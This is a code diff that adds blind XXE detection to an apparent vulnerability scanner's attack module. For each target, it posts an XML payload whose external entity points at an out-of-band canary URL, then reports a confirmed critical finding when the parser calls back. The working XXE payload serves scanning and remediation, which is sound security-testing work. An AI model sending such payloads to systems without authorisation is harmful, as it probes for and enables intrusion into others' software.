@@ -259,6 +259,50 @@ class XXE(AttackModule):
                                       response_headers=dict(resp.headers), response_body=resp.text),
                     tags=["xxe", "injection"],
                 ))
+        # Blind XXE: no file content reflected does not mean safe — an
+        # external entity pointing at the OAST canary confirms ONLY when
+        # the parser itself phones home with this probe's unique token.
+        oast = getattr(ctx, "oast", None)
+        if oast is not None:
+            confirmed_urls = {f.endpoint for f in findings}
+            probes = {}
+            try:
+                for url in sorted(targets - confirmed_urls):
+                    token, callback_url = oast.new_probe(
+                        label=f"blind xxe {url}")
+                    doc = ('<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe '
+                           f'SYSTEM "{callback_url}">]>'
+                           "<root><x>&xxe;</x></root>")
+                    resp = ctx.client.post(
+                        url, data=doc,
+                        headers={"Content-Type": "application/xml"})
+                    probes[token] = (url, doc, resp)
+                matched = oast.wait_any(list(probes), timeout=2.0)
+            except Exception:
+                matched = {}
+            for token, cb in matched.items():
+                url, doc, resp = probes[token]
+                findings.append(Finding(confidence="confirmed",
+                    title="XXE — blind external entity (confirmed via OAST canary callback)",
+                    severity="critical",
+                    category="injection",
+                    endpoint=url,
+                    description=(
+                        "The XML parser resolved an external entity pointing "
+                        "at the OAST canary and phoned home with this probe's "
+                        f"unique token (from {cb.source} at {cb.timestamp}) — "
+                        "blind XXE proven out-of-band, no file content needed."
+                    ),
+                    remediation="Disable external entity resolution (DTD/entities); use a hardened parser config.",
+                    evidence=Evidence(
+                        method="POST", url=url, request_body=doc,
+                        status=resp.status_code if resp is not None else None,
+                        response_body=(
+                            f"canary callback received: token matched for "
+                            f"blind xxe {url} from {cb.source} at "
+                            f"{cb.timestamp} ({cb.method} {cb.path})")),
+                    tags=["xxe", "injection", "blind", "oast", "oob"],
+                ))
         return findings
 
 
